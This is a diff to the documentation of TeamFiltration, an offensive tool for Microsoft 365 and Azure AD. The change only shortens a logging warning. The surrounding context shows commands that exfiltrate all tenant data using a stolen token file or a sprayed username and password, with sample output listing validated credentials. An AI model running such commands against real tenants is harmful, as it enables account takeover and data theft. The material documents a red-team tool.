@@ -12,7 +12,7 @@ Then feed that `.roadtools_auth` file into TeamFiltration:
 ```
 [♥] TeamFiltration V3.5.1 PUBLIC, created by @Flangvik at @TrustedSec
 [+] Args parsed --config C:\config.txt --outpath C:\TeamFiltration --exfil --all --roadtools .roadtools_auth
-[!] The exfiltration module does not use FireProx, ORIGIN IP WILL BE LOGGED, are you an adult? (Y/N)
+[!] ORIGIN IP WILL BE LOGGED, are you an adult? (Y/N)
 [+] Exfiltrating data from user test@example.com
 [EXFIL] 01.03.2023 14:10:38 EST Exfiltrating AAD users and groups via MS AD Graph API
 [EXFIL] 01.03.2023 14:10:44 EST Exfiltrating AAD users and groups via MS graph API
@@ -39,7 +39,7 @@ If the login is blocked by MFA / Conditional Access, TeamFiltration will attempt
 [♥] TeamFiltration VX.X.X PUBLIC, created by @Flangvik at @TrustedSec
 [+] Args parsed --config C:\config.txt --outpath C:\TeamFiltration --exfil --all --username dave@example.com --password Passw0rd123!
 
-[!] The exfiltration module does not use FireProx, ORIGIN IP WILL BE LOGGED, are you an adult? (Y/N)
+[!] ORIGIN IP WILL BE LOGGED, are you an adult? (Y/N)
 [SPRAY] 01.03.2023 14:02:11 EST Sprayed dave@example.com:Passw0rd123!     => VALID NO MFA!
 [SPRAY] 01.03.2023 14:02:19 EST Refreshed a token for => https://graph.microsoft.com
 [SPRAY] 01.03.2023 14:02:29 EST Refreshed a token for => https://api.spaces.skype.com
